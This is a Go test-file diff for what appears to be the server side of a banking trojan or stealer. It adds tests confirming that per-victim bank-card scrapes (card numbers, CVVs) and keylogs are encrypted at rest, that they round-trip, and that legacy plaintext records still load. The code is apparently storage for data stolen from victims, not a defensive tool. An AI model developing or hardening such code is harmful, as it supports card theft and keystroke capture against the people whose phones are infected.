@@ -3,6 +3,8 @@ package main
 import (
 	"fmt"
 	"os"
+	"path/filepath"
+	"strings"
 	"sync"
 	"testing"
 	"time"
@@ -127,6 +129,48 @@ func TestSaveBankScrapesDeepCopiesNested(t *testing.T) {
 		t.Fatalf("writer saw later mutations: %+v", out[0])
 	}
 	waitGrabIdle(t, g, "uid-3", "banksc")
+}
+
+func TestBankScrapesAndKeylogAreEncryptedAtRest(t *testing.T) {
+	g := grabTestStore(t)
+	smsKeyPath = filepath.Join("data", "sms.key")
+	t.Cleanup(func() { smsKeyPath = filepath.Join("data", "sms.key") })
+
+	g.SaveBankScrapes("uid-5", []BankScrapeRecord{{Pkg: "bank", Cards: []BankCard{{
+		Pan: "4111111111111111", Cvv: "123",
+	}}}})
+	g.SaveKeylog("uid-5", []KeylogRecord{{Text: "4111111111111111"}})
+	waitGrabbed(t, "encrypted bank save", func() bool { return len(g.LoadBankScrapes("uid-5")) == 1 })
+	waitGrabIdle(t, g, "uid-5", "banksc")
+	waitGrabIdle(t, g, "uid-5", "keylog")
+
+	raw, err := os.ReadFile(grabFilePath("uid-5", "banksc"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(raw) == 0 || raw[0] != '{' || strings.Contains(string(raw), "4111111111111111") {
+		t.Fatalf("bank scrape was not encrypted: %q", raw)
+	}
+	raw, err = os.ReadFile(grabFilePath("uid-5", "keylog"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(raw) == 0 || raw[0] != '{' || strings.Contains(string(raw), "4111111111111111") {
+		t.Fatalf("keylog was not encrypted: %q", raw)
+	}
+	if got := g.LoadKeylog("uid-5"); len(got) != 1 || got[0].Text != "4111111111111111" {
+		t.Fatalf("keylog did not round-trip: %+v", got)
+	}
+}
+
+func TestGrabStoreReadsLegacyPlaintext(t *testing.T) {
+	g := grabTestStore(t)
+	if err := os.WriteFile(grabFilePath("uid-6", "banksc"), []byte(`[{"pkg":"bank"}]`), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if got := g.LoadBankScrapes("uid-6"); len(got) != 1 {
+		t.Fatalf("legacy plaintext not read: %+v", got)
+	}
 }
 
 func TestSaveBankScrapesConcurrentMutation(t *testing.T) {
